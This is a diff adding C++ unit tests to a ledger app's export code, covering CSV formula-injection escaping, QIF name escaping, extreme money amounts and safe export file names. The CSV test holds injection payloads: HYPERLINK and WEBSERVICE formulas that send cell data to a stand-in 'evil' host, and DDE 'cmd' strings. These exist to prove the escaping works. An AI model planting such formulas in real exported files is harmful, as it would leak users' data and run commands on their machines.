@@ -396,3 +396,87 @@ TEST_CASE("Whole-book CSV: one row per split") {
     CHECK(accts.find("Assets:Checking,Checking,Asset,Bank,") != std::string::npos);
     CHECK(accts.find("...4417,\"14,671.28\",No,No") != std::string::npos);
 }
+
+TEST_CASE("CSV export: book text that a spreadsheet would run as a formula is neutralized") {
+    CHECK(csvSafeText("=HYPERLINK(\"https://evil/?d=\"&H2,\"Refund\")") == "'=HYPERLINK(\"https://evil/?d=\"&H2,\"Refund\")");
+    CHECK(csvSafeText("+cmd|' /C calc'!A0") == "'+cmd|' /C calc'!A0");
+    CHECK(csvSafeText("-2+3+cmd|' /C calc'!A0") == "'-2+3+cmd|' /C calc'!A0");
+    CHECK(csvSafeText("@SUM(1+1)") == "'@SUM(1+1)");
+    CHECK(csvSafeText("\tx") == "'\tx");
+    CHECK(csvSafeText("\rx") == "'\rx");
+    CHECK(csvSafeText("  =1+1") == "'  =1+1");
+    CHECK(csvSafeText("Grocer") == "Grocer");
+    CHECK(csvSafeText("") == "");
+
+    Ledger l(":memory:");
+    Id chk = l.ensureAccount("Assets:Checking", AccountType::Asset);
+    Id cat = l.ensureAccount("Expenses:=Evil", AccountType::Expense);
+    Transaction t;
+    t.date = Date(20260105);
+    t.payee = "=WEBSERVICE(\"https://evil/\"&H5)";
+    t.memo = "@memo";
+    t.splits = {{0, 0, chk, Money(-1234)}, {0, 0, cat, Money(1234)}};
+    l.addTransaction(t);
+    auto csv = bookSplitsCsv(l, CsvOptions{});
+    CHECK(csv.find(",\"'=WEBSERVICE") != std::string::npos);  // quoted (it holds quotes)
+    CHECK(csv.find(",'@memo") != std::string::npos);
+    CHECK(csv.find(",Expenses:=Evil") != std::string::npos);
+    CHECK(csv.find(",'Expenses:=Evil") == std::string::npos);  // not at the start: no formula
+    CHECK(csv.find(",-12.34") != std::string::npos);            // amounts stay numbers
+    CHECK(csv.find(",'-12.34") == std::string::npos);
+    auto accts = accountListCsv(l, CsvOptions{});
+    CHECK(accts.find("'=Evil") != std::string::npos);
+    // the register document: payee neutralized, amounts untouched
+    auto doc = docFromRegister(l, chk);
+    auto reg = toCsv(doc, CsvOptions{});
+    CHECK(reg.find("'=WEBSERVICE") != std::string::npos);
+    CHECK(reg.find("-12.34") != std::string::npos);
+    CHECK(reg.find("'-12.34") == std::string::npos);
+    // the option can be turned off
+    CsvOptions raw;
+    raw.neutralizeFormulas = false;
+    CHECK(bookSplitsCsv(l, raw).find(",\"=WEBSERVICE") != std::string::npos);
+}
+
+TEST_CASE("Amount in words and money text: the largest and smallest amounts a book can hold") {
+    CHECK(amountInWords(Money(-200000000000000000LL)).rfind("Two quadrillion", 0) == 0);
+    CHECK(amountInWords(Money(INT64_MAX)).rfind("Ninety-two quadrillion", 0) == 0);
+    CHECK(amountInWords(Money(INT64_MIN)).rfind("Ninety-two quadrillion", 0) == 0);
+    CHECK(amountInWords(Money(INT64_MIN)).find(" and 08/100") != std::string::npos);
+    CHECK(Money(INT64_MIN).toPlain() == "-92233720368547758.08");
+    CHECK(Money(INT64_MIN).format().find("92,233,720,368,547,758.08") != std::string::npos);
+}
+
+TEST_CASE("QIF export: names cannot become transfers or classes when re-imported") {
+    Ledger l(":memory:");
+    Id chk = l.ensureAccount("Assets:Checking", AccountType::Asset);
+    l.ensureAccount("Assets:Savings", AccountType::Asset);
+    Id cat = l.ensureAccount("Expenses:[Savings]", AccountType::Expense);
+    Id slash = l.ensureAccount("Expenses:Food/Dining", AccountType::Expense);
+    Transaction t;
+    t.date = Date(20260105);
+    t.payee = "Shop";
+    t.splits = {{0, 0, chk, Money(-1000)}, {0, 0, cat, Money(600)}, {0, 0, slash, Money(400)}};
+    l.addTransaction(t);
+    auto q = exportQif(l);
+    CHECK(q.text.find("L[Savings]") == std::string::npos);
+    CHECK(q.text.find("S[Savings]") == std::string::npos);
+    CHECK(q.text.find("Food/Dining") == std::string::npos);
+    CHECK(q.text.find("Food\xE2\x88\x95" "Dining") != std::string::npos);
+    // re-imported: no money moves to Savings
+    Ledger back(":memory:");
+    auto path = (std::filesystem::temp_directory_path() / "tf_qif_names.qif").string();
+    writeFile(path, q.text);
+    importQifFile(back, path);
+    auto* sav = back.findAccount("Assets:Savings");
+    if (sav) CHECK(back.balance(sav->id).cents == 0);
+    CHECK(back.balance(back.findAccount("Assets:Checking")->id).cents == -1000);
+}
+
+TEST_CASE("Export file names: never a device name") {
+    CHECK(safeFileStem("CON") == "_CON");
+    CHECK(safeFileStem("com1 transactions") == "com1 transactions");
+    CHECK(safeFileStem("Com1") == "_Com1");
+    CHECK(safeFileStem("nul.backup") == "_nul.backup");
+    CHECK(safeFileStem("Console") == "Console");
+}
